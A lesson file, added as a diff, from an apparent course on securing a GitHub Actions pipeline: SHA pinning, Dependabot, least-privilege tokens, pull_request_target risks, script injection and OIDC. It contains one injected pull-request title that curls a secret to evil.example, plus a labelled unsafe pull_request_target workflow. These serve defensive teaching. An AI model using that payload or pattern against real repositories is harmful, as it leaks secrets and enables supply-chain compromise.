@@ -1,0 +1,273 @@
+---
+title: Securing Your Pipelines
+description: Lock down the Learn Café's pipeline. Pin every action to a full commit SHA and let Dependabot keep the pins fresh, give the GITHUB_TOKEN only the permissions each job needs, see why pull_request_target and untrusted text in scripts are dangerous, and prove who a deploy job is with a short-lived OIDC token instead of a long-lived cloud key.
+estimatedMinutes: 30
+recommendedLessons:
+  - ci-cd-with-github-actions/workflows-jobs-steps
+  - ci-cd-with-github-actions/environments-approvals-deployments
+  - secure-coding/dependencies-and-supply-chain
+  - secure-coding/injection
+  - secure-coding/secrets-and-configuration
+  - docker/container-security-basics
+  - ci-cd-with-github-actions/secrets-variables
+  - ci-cd-with-github-actions/triggers-events
+  - ci-cd-with-github-actions/running-tests-on-every-push
+relatedCheatsheets:
+  - pipeline-security-checklist
+  - workflow-syntax
+lastVerified:
+  date: 2026-12-05
+  tools:
+    Git: '2.47'
+    GitHub CLI: '2.103.3'
+    actions/checkout: 'v7.0.1'
+    actions/setup-python: 'v7.1.0'
+    actions/upload-artifact: 'v7.0.2'
+    actions/download-artifact: 'v8.0.2'
+    docker/login-action: 'v4.8.0'
+    actionlint: '1.7.12'
+    act: '0.2.99'
+---
+
+<Overview>
+The Learn Café's pipeline can now test, build, push and deploy the café. That makes it powerful, and anything powerful is worth attacking. A workflow runs code you didn't write (every action you `uses`), it holds secrets such as `DEPLOY_TOKEN`, and it gets a token that can change your repository. If an attacker can change what your pipeline runs, they don't need to break into the café: the pipeline will deploy their code for them.
+
+This Lesson closes the four most common ways in. You'll **pin every action to a full commit SHA**, so the code you use can't be swapped under you, and let **Dependabot** keep those pins up to date. You'll give the built-in `GITHUB_TOKEN` **least-privilege `permissions`**: read-only by default, with write access only for the one job that needs it. You'll learn why the **`pull_request_target`** trigger is so risky, and how untrusted text, such as a pull request's title, can turn into commands in your scripts. And you'll see why **OIDC**, a short-lived token GitHub gives to one job, is much safer than storing a long-lived cloud key as a secret.
+
+None of this slows the café's pipeline down, and most of it is a few lines of YAML. In three Terminal Labs you'll look up the commit SHA behind an action's version tag, let `actionlint` catch a dangerous workflow copied from the internet, then merge the secured pipeline and read the claims inside the OIDC token its production job received.
+</Overview>
+
+<Step id="the-pipeline-is-a-target" title="Your pipeline is worth attacking">
+Think about who the café trusts with the keys to the shop. The pipeline has more keys than anyone:
+
+| The pipeline has | So an attacker who controls it could |
+| ---------------- | ------------------------------------ |
+| Code from other people: every action in a `uses` step | Run their own code inside your jobs, by changing that action |
+| Secrets: `ADMIN_TOKEN`, `DEPLOY_TOKEN` | Copy them and use them anywhere |
+| The `GITHUB_TOKEN`, which can push code and packages | Change your code, or push a poisoned image |
+| A way to production | Deploy whatever they like to customers |
+
+An attack through the tools and code you depend on, rather than your own code, is called a **supply chain attack**. They are real: in 2025 a popular action called `tj-actions/changed-files` was changed so that every workflow using it printed its secrets into its logs, and thousands of repositories were affected.
+
+The defences in this Lesson each close one door:
+
+| Door | Defence | Step |
+| ---- | ------- | ---- |
+| An action changes under you | Pin it to a full commit SHA | Pin actions to a commit SHA |
+| A job can do more than it needs | Least-privilege `permissions` | Give each job only the permissions it needs |
+| Someone else's code runs with your secrets | Don't use `pull_request_target` to run pull requests | pull_request_target |
+| Untrusted text becomes a command | Pass it through `env` | Keep untrusted text out of your scripts |
+| A stolen cloud key works for years | OIDC instead of stored keys | OIDC |
+
+One door is already shut. Since Lesson 4, a ruleset lets changes reach `main` only through a pull request whose Lint and Test checks pass, so nobody, you included, can slip a change to the workflows straight onto `main`.
+</Step>
+
+<Step id="pin-to-a-sha" title="Pin actions to a commit SHA">
+Since Lesson 2, the café has used actions like this:
+
+```yaml caption="A version tag: whatever v7 means today"
+      - uses: actions/checkout@v7
+```
+
+`v7` is a Git **tag**. A tag is just a name pointing at a commit, and its owner can move it to a different commit at any time. Normally they move it to a newer release, on purpose. But if someone took over the action's repository, they could point `v7` at a commit of their own, and your next run would use it without any change on your side. Even a specific tag such as `v7.0.1` can be moved.
+
+A commit's **SHA**, the 40-character ID from Git, can't be moved. It's a fingerprint of exactly that code, so a different commit always has a different SHA. Pin each action to the full SHA, and put the version in a comment so people (and Dependabot) can still read it:
+
+```yaml caption="Pinned: always exactly this commit of actions/checkout"
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+```
+
+| `uses:` | Can it change under you? |
+| ------- | ------------------------ |
+| `actions/checkout@v7` | Yes: the tag moves with each release, and could be moved by an attacker |
+| `actions/checkout@v7.0.1` | Yes, if someone moves the tag, though that's unusual |
+| `actions/checkout@3d3c42e5...90b1 # v7.0.1` | No: the SHA is that exact code, forever |
+
+To find the SHA behind a tag, ask Git or GitHub. `git ls-remote` lists the tags of a repository without downloading it, and `gh api` can read one tag from GitHub's API. Always use the **full** 40-character SHA: a short one could match a different commit someone pushes later.
+
+In this Terminal Lab you're in your copy of the café, at the end of Lesson 9. Find the actions you use, then look up the SHAs to pin them to.
+
+<TerminalLab id="pin-the-actions" />
+</Step>
+
+<Step id="dependabot" title="Keep the pins fresh with Dependabot">
+Pinning has a cost: a pinned action never updates by itself, so you'd miss bug fixes and security fixes. **Dependabot**, a robot built into GitHub, fixes that. It checks your pins every week and opens a pull request when a new version comes out, changing the SHA **and** the version comment together. The pull request runs your checks like any other, so you see whether the update breaks anything before you merge it.
+
+Turn it on with one file:
+
+```yaml caption=".github/dependabot.yml: weekly updates for the pinned actions and for Python packages"
+version: 2
+updates:
+  - package-ecosystem: github-actions
+    directories: ['/', '/.github/actions/*']
+    schedule:
+      interval: weekly
+  - package-ecosystem: pip
+    directory: /
+    schedule:
+      interval: weekly
+```
+
+| Key | What it means |
+| --- | ------------- |
+| `package-ecosystem: github-actions` | Update the `uses:` lines in workflows and actions |
+| `directories` | Where to look: `/` covers `.github/workflows`, and `/.github/actions/*` covers the café's composite action |
+| `package-ecosystem: pip` | Also update `requirements.txt` and `requirements-dev.txt` |
+| `schedule: interval: weekly` | Check once a week |
+
+Pinned SHAs plus Dependabot gives you both: code that can't change without you seeing it, and updates that still arrive, as pull requests you review.
+</Step>
+
+<Step id="least-privilege" title="Give each job only the permissions it needs">
+Every job gets a token called **`GITHUB_TOKEN`**, made fresh for the run and thrown away when it ends. Actions use it to talk to GitHub: `actions/checkout` uses it to fetch the code, and in Lesson 7 the image job used it to push to the registry. What it may do is set by **permissions**, and depending on your repository's settings, the default can include writing code, issues, packages and more.
+
+**Least privilege** means giving each job only what it needs, so that a job that goes wrong can do as little damage as possible. Set a read-only default at the top of the workflow, then add more only where it's needed:
+
+```yaml caption=".github/workflows/ci.yml: read-only for every job, unless the job says otherwise"
+permissions:
+  contents: read
+
+jobs:
+  # ...
+  publish:
+    permissions:
+      contents: read
+      packages: write
+```
+
+| Where | Permissions | Why |
+| ----- | ----------- | --- |
+| Top of the workflow | `contents: read` | Every job can read the code, and nothing else |
+| `publish` | `contents: read`, `packages: write` | It's the only job that pushes the image |
+| `deploy-production` | `contents: read`, `id-token: write` | It asks for an OIDC token, later in this Lesson |
+
+As soon as you list any permissions, every permission you **don't** list is `none`. That's why `publish` lists `contents: read` again: a job's own `permissions` replace the top-level ones rather than adding to them.
+
+Two more small settings finish the job:
+
+| Setting | What it does |
+| ------- | ------------ |
+| `persist-credentials: false` on `actions/checkout` | Checkout normally saves the token in the copy's Git settings, where any later step could read it. This stops it |
+| `timeout-minutes: 10` on a job | A stuck or hijacked job is stopped after 10 minutes instead of the default six hours |
+</Step>
+
+<Step id="pull-request-target" title="Why pull_request_target is dangerous">
+Your copy of the café is public, so anyone can fork it and open a pull request. Their code then runs in your pipeline. GitHub keeps that safe with the normal **`pull_request`** trigger: a pull request from a fork runs with a **read-only** `GITHUB_TOKEN` and **no secrets**. Whatever their code does, it has nothing to steal. (On a public repository, GitHub also asks you to approve the first run from a new contributor.)
+
+**`pull_request_target`** is a different trigger for the same event, made for jobs like labelling or commenting on a pull request. It runs in the context of **your** repository instead: your workflow file from `main`, **with your secrets and a token that can write**. That's safe only while the job never runs the pull request's code. The moment it checks that code out and runs it, a stranger's code runs with your keys:
+
+```yaml caption="Don't do this: a stranger's code, run with your secrets"
+on: pull_request_target
+
+jobs:
+  thank:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          ref: ${{ github.event.pull_request.head.sha }} # the pull request's code
+      - run: python -m pytest # runs their tests, and anything else they added
+```
+
+An attacker only needs to add a test, or change `requirements-dev.txt`, that sends your secrets to their server.
+
+| What happens | `pull_request` | `pull_request_target` |
+| ------------ | -------------- | --------------------- |
+| Which workflow file | The one in the pull request | The one on your `main` |
+| Secrets from a fork's pull request | None | All of them |
+| `GITHUB_TOKEN` from a fork's pull request | Read-only | Can write |
+| Safe to run the pull request's code? | Yes | **No** |
+
+The café's rule is simple: **use `pull_request` to build and test pull requests, and don't use `pull_request_target` at all.** Its pipeline has no `pull_request_target` trigger.
+</Step>
+
+<Step id="untrusted-input" title="Keep untrusted text out of your scripts">
+Some values in a workflow come from people you don't control: a pull request's title, a branch name, an issue's text. GitHub pastes `${{ }}` expressions into a `run` script **before** the shell runs it. So if the text contains shell commands, they become part of your script. This is called **script injection**:
+
+```yaml caption="Unsafe: the title is pasted into the script"
+      - run: echo "Thanks for ${{ github.event.pull_request.title }}!"
+```
+
+A pull request titled `a" && curl https://evil.example/$DEPLOY_TOKEN && echo "` turns that line into three commands, and the middle one sends a secret away.
+
+The fix is to pass the value in through `env`. Then the shell sees a variable holding some text, and never runs that text as a command:
+
+```yaml caption="Safe: the title reaches the script as an environment variable"
+      - env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: echo "Thanks for $TITLE!"
+```
+
+The café's workflows already do this everywhere, even for values it trusts, such as `IMAGE` in the deploy steps. It's a good habit: you never have to work out whether a value is safe.
+
+**actionlint**, a checker for workflow files, spots many of these mistakes for you. It runs in Docker, so there's nothing to install. In this Terminal Lab, you've copied a "thank contributors" workflow from a blog post into your copy of the café. Check it before you commit it.
+
+<TerminalLab id="catch-the-injection" />
+</Step>
+
+<Step id="oidc" title="OIDC instead of long-lived cloud keys">
+A real café would deploy to a cloud, such as AWS, Azure or Google Cloud. The old way was to make a **cloud access key** and save it as a secret. That key works for anyone who has it, from anywhere, **until someone remembers to delete it**, often years later. If it leaks once, through a log, a bad action or a `pull_request_target` mistake, it can be used again and again.
+
+**OpenID Connect (OIDC)** removes the stored key altogether:
+
+1. Once, you tell the cloud: "trust tokens from GitHub, but only for the repository `you/learn-cafe-ci`, in the environment `production`".
+2. When the deploy job runs, it asks GitHub for an **OIDC token**: a signed note saying who and where this job is.
+3. The job gives that token to the cloud. The cloud checks GitHub's signature and the details, then hands back cloud credentials that expire in about an hour.
+
+| What | Long-lived cloud key | OIDC |
+| ---- | -------------------- | ---- |
+| Stored in GitHub as a secret | Yes | No: nothing to steal |
+| Lasts | Until deleted, often years | Minutes; the cloud credentials about an hour |
+| Works from | Anywhere, for anyone holding it | Only this repository, environment and branch |
+| You have to rotate it | Yes, by hand | No: every run gets a new one |
+
+A job can only ask for an OIDC token if it has the `id-token: write` permission, so give it only to the deploy job. The café's production job shows what its token says. It prints the token's **claims**, the facts GitHub signed, and never the token itself:
+
+```yaml caption=".github/workflows/ci.yml: production may ask for an OIDC token"
+  deploy-production:
+    environment:
+      name: production
+      url: ${{ vars.CAFE_URL }}
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: Show what an OIDC token proves
+        # ...asks GitHub for a token, then prints its claims
+```
+
+| Claim | What it says | In the café's token |
+| ----- | ------------ | ------------------- |
+| `iss` | Who signed it | `https://token.actions.githubusercontent.com`, GitHub |
+| `aud` | Who it's for | `learn-cafe`, the name the job asked for |
+| `sub` | Exactly which job this is | `repo:you/learn-cafe-ci:environment:production` |
+
+The `sub` claim is what the cloud checks. A job in someone's fork, or in your staging environment, gets a different `sub`, so the cloud refuses it. The café has no cloud account, so its token stops there; with a real cloud you'd use its official login action, such as `aws-actions/configure-aws-credentials` or `azure/login`, which do steps 2 and 3 for you.
+</Step>
+
+<Step id="push-the-secured-pipeline" title="Merge the secured pipeline">
+Here's everything the café changed in this Lesson, in one place:
+
+| File | Change |
+| ---- | ------ |
+| `ci.yml`, `python-checks.yml`, `action.yml` | Every action pinned to a full SHA with a `# vX.Y.Z` comment |
+| `ci.yml`, `python-checks.yml` | `permissions: contents: read` at the top; `packages: write` and `id-token: write` only where needed |
+| Every `actions/checkout` | `persist-credentials: false` |
+| Every job | `timeout-minutes` |
+| `deploy-production` | The OIDC step, with `id-token: write` |
+| `.github/dependabot.yml` | New: weekly updates for actions and pip |
+
+Untrusted values already reach scripts through `env`, and there's no `pull_request_target` trigger. (To start from here, run `start-lesson.sh --done 10` on your copy.)
+
+In this Terminal Lab, you've made all of these changes. Put them on a branch, open a pull request, and merge it once the checks pass. When the run reaches production, approve it as you did in Lesson 9, then read the claims in the token the production job received.
+
+<TerminalLab id="push-the-secured-pipeline" />
+</Step>
+
+<KeyPoints>
+- A pipeline runs other people's code with your secrets and a token that can write, so it is a target: secure it like production.
+- Pin every action to a full 40-character commit SHA, with the version in a comment; tags can be moved, SHAs can't, and Dependabot keeps the pins up to date with pull requests.
+- Set `permissions: contents: read` at the top of every workflow and add write permissions only on the job that needs them, such as `packages: write` to push an image.
+- `pull_request_target` runs with your secrets and a writable token, so never use it to check out and run a pull request's code; pass untrusted text such as a title to scripts through `env`, never `${{ }}` inside `run`.
+- OIDC (`id-token: write`) gives one job a short-lived signed token that a cloud can trust for one repository and environment, so there's no long-lived cloud key to store or leak.
+</KeyPoints>
